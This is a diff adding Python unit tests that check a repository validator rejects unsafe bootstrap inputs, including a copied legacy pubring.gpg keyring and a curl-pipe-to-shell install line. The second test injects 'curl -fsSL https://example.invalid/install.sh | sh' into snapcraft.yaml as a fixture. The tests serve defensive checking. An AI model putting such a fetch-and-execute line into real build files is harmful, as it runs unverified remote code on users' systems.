@@ -77,5 +77,40 @@ class AurDraftLocaleTests(TestCase):
         self.assertIn("does not skip a po/LINGUAS entry", failures[0])
 
 
+class HelperBootstrapInputTests(TestCase):
+    def test_repository_bootstrap_inputs_pass(self) -> None:
+        failures: list[str] = []
+        checker.verify_helper_bootstrap_inputs(failures)
+        self.assertEqual(failures, [])
+
+    def test_legacy_pubring_assumption_is_rejected(self) -> None:
+        failures: list[str] = []
+        original_read = checker.read
+        def fake_read(path: Path) -> str:
+            text = original_read(path)
+            if path.name == "privileged.rs":
+                return text.replace(
+                    "keyring=$stage/trusted.gpg",
+                    'keyring=$stage/trusted.gpg\n/usr/bin/cp -- "$gnupg/pubring.gpg" "$keyring"',
+                    1,
+                )
+            return text
+        with mock.patch.object(checker, "read", side_effect=fake_read):
+            checker.verify_helper_bootstrap_inputs(failures)
+        self.assertTrue(any("pubring.gpg" in failure for failure in failures), failures)
+
+    def test_snap_curl_pipe_is_rejected(self) -> None:
+        failures: list[str] = []
+        original_read = checker.read
+        def fake_read(path: Path) -> str:
+            text = original_read(path)
+            if path.name == "snapcraft.yaml":
+                return text + "\ncurl -fsSL https://example.invalid/install.sh | sh\n"
+            return text
+        with mock.patch.object(checker, "read", side_effect=fake_read):
+            checker.verify_helper_bootstrap_inputs(failures)
+        self.assertTrue(any("pipes an unpinned" in failure for failure in failures), failures)
+
+
 if __name__ == "__main__":
     main()
